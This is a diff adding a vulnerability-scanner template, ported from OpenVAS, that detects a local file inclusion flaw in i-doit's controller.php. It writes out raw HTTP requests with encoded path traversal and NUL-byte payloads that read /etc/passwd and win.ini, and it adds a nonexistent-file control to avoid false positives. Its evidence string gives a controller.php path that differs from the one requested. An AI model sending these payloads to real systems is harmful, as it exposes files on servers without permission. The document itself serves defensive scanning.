@@ -1,0 +1,128 @@
+# i-doit controller.php lang parameter local file inclusion (no CVE)
+#
+# controller.php of i-doit includes the file named in the lang parameter; encoded "../" sequences ending in a NUL
+# byte plus ".jpg" read arbitrary files.
+#
+# Detection (QoD 75), under /idoit and the web root:
+#   1. index.php must carry the i-doit.org link and the "i-doit - " page title.
+#   2. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   3. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the path.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_i_doit_lang_parameter_lfi_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.902601); improvement: nonexistent-file control.
+uid: 77f83a4e-daa9-4e52-ac3f-586a269f3bdf
+name: "i-doit controller.php lang parameter local file inclusion"
+description: |
+  controller.php of i-doit includes the file named in its lang parameter without sanitising it, so encoded
+  traversal sequences ending in a NUL byte and .jpg read local files.
+
+  This check first recognises i-doit from the i-doit.org link and the page title of index.php under /idoit and the
+  web root, then requests controller.php with a traversal to /etc/passwd or windows/win.ini and reports the
+  application when the reply holds the file. The same request for a file that cannot exist must not return one.
+  The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [i-doit, lfi, php, traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.i-doit.org/"
+  # OpenVAS/Greenbone NASL 2011/gb_i_doit_lang_parameter_lfi_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/idoit", ""]
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {status: 0, body: ""}
+
+  - id: fetch-front
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: front
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(front.body) == "string" { front.body } else { "" };
+      #{ ok: front.status == 200 && ereg("i-doit\\.org", b) && ereg("<title>i-doit - </title>", b) }
+    store_as: gt
+
+  - id: probe-passwd
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/controller.php?load=&lang=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd%00.jpg HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/controller.php?load=&lang=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fwindows/win.ini%00.jpg HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'gt.ok && (pw.connected || wi.connected)'
+    send: "GET {{dir}}/controller.php?load=&lang=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/{{g.ctl}}%00.jpg HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "i-doit controller.php lang parameter local file inclusion"
+        description: "controller.php returned a local file for a traversal in the lang parameter, while the same request for a file that does not exist did not."
+        remediation: "Upgrade i-doit to a release that validates the lang parameter."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/sources/javascript/controller.php with a traversal in lang returned a local file"
+      stop: true
